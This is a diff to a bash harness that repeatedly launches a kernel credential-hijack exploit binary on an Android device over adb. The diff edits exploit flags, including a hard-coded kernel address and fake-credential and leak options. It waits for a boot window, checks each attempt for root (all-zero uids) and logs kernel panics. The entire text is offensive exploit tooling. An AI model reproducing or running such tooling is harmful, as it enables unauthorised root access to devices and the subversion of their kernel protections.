@@ -4,10 +4,10 @@
 cd "$(dirname "$0")/../.." || exit 1
 MAX=${1:-200}; DEV=192.168.31.142:5555
 MINUP=${MINUP:-130}   # ★A611b: 三星经验——开机 <120s 时写窗口关闭(ret=0)，必须等够 boot quiet window
-BIN=tmp/root/bin/glf.p121; EXP=42ce65e9ea00f68fd3d91bd87f27f263
+BIN=tmp/root/bin/glf.p125; EXP=0346c1626942034b94eae2f2b95fa050
 LOG=tmp/root/credhack_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=500 G12_LM_WAITER=1 G12_CREDHACK=0xffffff800a4e50d0 G12_CRED_REAL=1 G12_MMAP_EV=1"
+E="$BASE G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_LEAK_IN_W=1 G12_TASK_FROM_CUR=1 G12_LM_WAITER=1 G12_CRED_REAL=1 G12_MMAP_EV=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
@@ -28,6 +28,7 @@ for A in $(seq 1 $MAX); do
     case "$UU" in *"0	0	0	0"*) echo "★★★ HIT $UU" | tee -a $LOG; HIT=1; break;; esac
   done
   echo "ev=$(timeout 8 adb -s $DEV shell 'od -A n -t x4 /data/local/tmp/gl_ev.bin 2>/dev/null|head -2|tr -s " "' 2>/dev/null|tr -d '\r'|tr '\n' ' ')" >> $LOG
+  echo "mark=$(timeout 10 adb -s $DEV shell 'tail -3 /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r'|tr '\n' '|')" >> $LOG
   [ "$HIT" = "1" ] && { timeout 20 adb -s $DEV shell 'cat /proc/$(pidof glfZ)/status 2>/dev/null|head -8' > tmp/root/HIT_credhack.txt 2>&1; exit 0; }
   timeout 10 adb -s $DEV shell 'killall -9 glfZ 2>/dev/null' >/dev/null 2>&1
   N=$(timeout 12 adb -s $DEV shell 'ls -t /data/log/dumpstate_lastkmsg_*_KP.log.gz 2>/dev/null|head -1'|tr -d '\r')
